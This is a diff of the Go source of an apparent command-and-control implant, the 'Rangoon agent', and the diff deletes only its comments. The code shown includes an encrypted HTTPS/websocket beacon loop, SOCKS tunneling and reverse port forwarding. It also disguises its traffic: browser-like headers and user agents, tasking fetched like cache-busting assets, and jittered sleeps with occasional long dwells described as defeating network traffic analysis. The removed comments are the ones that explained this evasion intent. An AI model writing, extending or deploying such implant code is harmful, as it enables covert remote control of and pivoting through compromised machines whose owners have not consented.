@@ -1,5 +1,5 @@
-// Package implant is the Rangoon agent: a beacon loop over HTTPS with a
-// PSK-authenticated ECDH -> AES-256-GCM session.
+
+
 package implant
 
 import (
@@ -41,38 +41,38 @@ type agent struct {
 	mu      sync.Mutex
 	sleep   time.Duration
 	jitter  float64
-	pending []protocol.Result // completed results, sent on next beacon
+	pending []protocol.Result
 
-	streams map[string]net.Conn  // active tunneled connections (SOCKS)
-	upQ     []protocol.StreamMsg // pending stream msgs to the server
-	// downstream data that arrived before the dial completed, flushed
-	// in order once the connection is registered
+	streams map[string]net.Conn
+	upQ     []protocol.StreamMsg
+
+
 	downPending map[string][]protocol.StreamMsg
-	rfwds       map[string]net.Listener // rportfwd listeners by bind port
-	linkTCP     map[string]net.Listener // link_tcp listeners by bind port
+	rfwds       map[string]net.Listener
+	linkTCP     map[string]net.Listener
 	streamSeq   uint64
 	linkSeq     uint64
-	rspawnTo    []string // preferred future sacrificial process command; safe metadata only
+	rspawnTo    []string
 	rspawn      *rspawnState
 
-	sem chan struct{} // limits concurrent background jobs
+	sem chan struct{}
 
 	priv *ecdh.PrivateKey
 	sid  string
 	key  []byte
 
-	// mythicKey holds the parsed AES key when the payload was built with
-	// MythicCryptoType=aes256_hmac; nil keeps the plaintext Mythic MVP.
+
+
 	mythicKey []byte
 }
 
 const (
 	streamChunk    = 32 * 1024
-	streamFastPoll = 300 * time.Millisecond // beacon interval while streams are open
+	streamFastPoll = 300 * time.Millisecond
 	streamDialWait = 10 * time.Second
 )
 
-// Run starts the beacon loop; it only returns on error.
+
 func Run() error {
 	sleepSec, _ := strconv.Atoi(config.SleepStr)
 	if sleepSec <= 0 {
@@ -93,7 +93,7 @@ func Run() error {
 		downPending: make(map[string][]protocol.StreamMsg),
 		rfwds:       make(map[string]net.Listener),
 		linkTCP:     make(map[string]net.Listener),
-		sem:         make(chan struct{}, 8), // max concurrent background jobs
+		sem:         make(chan struct{}, 8),
 	}
 
 	if transport.NormalizeType(config.Transport) == transport.TypeMythicHTTP {
@@ -107,7 +107,7 @@ func Run() error {
 	for {
 		reply, err := a.beacon()
 		if err != nil {
-			// lab-grade resilience: retry after a sleep instead of dying
+
 			time.Sleep(a.currentSleep())
 			continue
 		}
@@ -149,8 +149,8 @@ func agentTLSConfig() *tls.Config {
 	return cfg
 }
 
-// executeAsync runs a task in the background job pool so the beacon loop
-// keeps answering while long tasks (scans, big reads) are still running.
+
+
 func (a *agent) executeAsync(t protocol.Task) {
 	go func() {
 		a.sem <- struct{}{}
@@ -203,7 +203,7 @@ func (a *agent) handshake() error {
 	a.key = key
 	a.sid = resp.SessionID
 
-	// register (encrypted): hello with agent metadata
+
 	inner := protocol.Inner{Type: "hello", Meta: collectMeta(a)}
 	if _, err := a.encrypted(inner); err != nil {
 		return err
@@ -211,8 +211,8 @@ func (a *agent) handshake() error {
 	return nil
 }
 
-// beacon sends pending results and stream traffic, returns the server's
-// reply (tasks + stream control/data).
+
+
 func (a *agent) beacon() (*protocol.Inner, error) {
 	inner := protocol.Inner{Type: "ping", Meta: collectMeta(a)}
 	a.mu.Lock()
@@ -254,7 +254,7 @@ func (a *agent) encrypted(inner protocol.Inner) (*protocol.Inner, error) {
 		return nil, err
 	}
 	if resp == nil {
-		// 304-style idle beacon: nothing pending
+
 		return &protocol.Inner{Type: "ok"}, nil
 	}
 	if resp.Type == "error" {
@@ -272,7 +272,7 @@ func (a *agent) encrypted(inner protocol.Inner) (*protocol.Inner, error) {
 	return &out, nil
 }
 
-// userAgentPool dresses the beacon as ordinary browsing/software traffic.
+
 var userAgentPool = []string{
 	"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4 Safari/605.1.15",
 	"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36",
@@ -286,7 +286,7 @@ func randInt(n int) int {
 	return int(rand.Uint64() % uint64(n))
 }
 
-// dressRequest applies browser-style headers to outbound beacons.
+
 func dressRequest(req *http.Request) {
 	req.Header.Set("User-Agent", agentUserAgent)
 	req.Header.Set("Accept", "application/json, text/plain, */*")
@@ -311,7 +311,7 @@ func (a *agent) post(env *protocol.Envelope) (*protocol.Envelope, error) {
 	}
 	defer resp.Body.Close()
 
-	// GET/POST split: 304 = idle revalidation, ETag = fetch tasking via GET
+
 	if resp.StatusCode == http.StatusNotModified {
 		dbgPrint("agent: idle beacon (304)")
 		return nil, nil
@@ -329,7 +329,7 @@ func (a *agent) post(env *protocol.Envelope) (*protocol.Envelope, error) {
 	return out, err
 }
 
-// fetchPending GETs the tasking payload like a cache-busting asset fetch.
+
 func (a *agent) fetchPending(token string) (*protocol.Envelope, error) {
 	endpoint := a.httpEndpoint()
 	parsed, err := neturl.Parse(endpoint)
@@ -433,7 +433,7 @@ func (a *agent) websocket(env *protocol.Envelope) (*protocol.Envelope, error) {
 	return out, err
 }
 
-// wsHeaders dresses the websocket upgrade like a browser session.
+
 func (a *agent) wsHeaders() map[string]string {
 	return map[string]string{
 		"User-Agent":      agentUserAgent,
@@ -547,7 +547,7 @@ func (a *agent) sleepFor() {
 	fast := len(a.streams) > 0
 	a.mu.Unlock()
 
-	// keep tunnels responsive: poll quickly while streams are open
+
 	if fast {
 		time.Sleep(streamFastPoll)
 		return
@@ -555,15 +555,15 @@ func (a *agent) sleepFor() {
 	if jitter > 0 {
 		d = time.Duration(float64(d) * (1 - jitter + 2*jitter*rand.Float64()))
 	}
-	// rare long dwell: breaks the periodic-beacon pattern that NTA
-	// detects even under uniform jitter
+
+
 	if rand.Float64() < 0.05 {
 		d *= time.Duration(3 + randInt(3))
 	}
 	time.Sleep(d)
 }
 
-// queueStream buffers an upstream stream message for the next beacon.
+
 func (a *agent) queueStream(m protocol.StreamMsg) {
 	if os.Getenv("RG_DBG") != "" {
 		fmt.Fprintf(os.Stderr, "agent: queue %s %s len=%d\n", m.ID, m.Op, len(m.Data))
@@ -573,7 +573,7 @@ func (a *agent) queueStream(m protocol.StreamMsg) {
 	a.mu.Unlock()
 }
 
-// handleServerStreams processes dial/data/close ops from the server.
+
 func (a *agent) handleServerStreams(msgs []protocol.StreamMsg) {
 	for _, m := range msgs {
 		switch m.Op {
@@ -583,7 +583,7 @@ func (a *agent) handleServerStreams(msgs []protocol.StreamMsg) {
 			a.mu.Lock()
 			conn := a.streams[m.ID]
 			if conn == nil {
-				// dial still in flight - buffer and flush after connect
+
 				a.downPending[m.ID] = append(a.downPending[m.ID], m)
 				a.mu.Unlock()
 				continue
@@ -602,7 +602,7 @@ func (a *agent) handleServerStreams(msgs []protocol.StreamMsg) {
 	}
 }
 
-// streamDial connects to the target (SOCKS) and pumps bytes upstream.
+
 func (a *agent) streamDial(id, addr string) {
 	conn, err := net.DialTimeout("tcp", addr, streamDialWait)
 	if err != nil {
@@ -617,7 +617,7 @@ func (a *agent) streamDial(id, addr string) {
 	a.mu.Unlock()
 	a.queueStream(protocol.StreamMsg{ID: id, Op: "open"})
 
-	// flush data that arrived while the dial was in flight
+
 	for _, pm := range pending {
 		if _, err := conn.Write(pm.Data); err != nil {
 			a.closeLocalStream(id, conn)
@@ -627,7 +627,7 @@ func (a *agent) streamDial(id, addr string) {
 	a.streamPump(id, conn)
 }
 
-// closeLocalStream removes and closes a stream, notifying the server.
+
 func (a *agent) closeLocalStream(id string, conn net.Conn) {
 	a.mu.Lock()
 	delete(a.streams, id)
@@ -636,7 +636,7 @@ func (a *agent) closeLocalStream(id string, conn net.Conn) {
 	a.queueStream(protocol.StreamMsg{ID: id, Op: "close"})
 }
 
-// streamPump relays target->server bytes until the connection dies.
+
 func (a *agent) streamPump(id string, conn net.Conn) {
 	buf := make([]byte, streamChunk)
 	for {
@@ -653,8 +653,8 @@ func (a *agent) streamPump(id string, conn net.Conn) {
 	}
 }
 
-// startRportfwd binds a listener locally; accepted connections are
-// tunneled to the server, which dials the real destination.
+
+
 func (a *agent) startRportfwd(bindPort, dest string) (string, error) {
 	a.mu.Lock()
 	if _, exists := a.rfwds[bindPort]; exists {
@@ -692,7 +692,7 @@ func (a *agent) startRportfwd(bindPort, dest string) (string, error) {
 	return fmt.Sprintf("rportfwd listening on 0.0.0.0:%s -> %s (via server)", bindPort, dest), nil
 }
 
-// stopRportfwd closes a previously bound listener.
+
 func (a *agent) stopRportfwd(bindPort string) (string, error) {
 	a.mu.Lock()
 	ln := a.rfwds[bindPort]
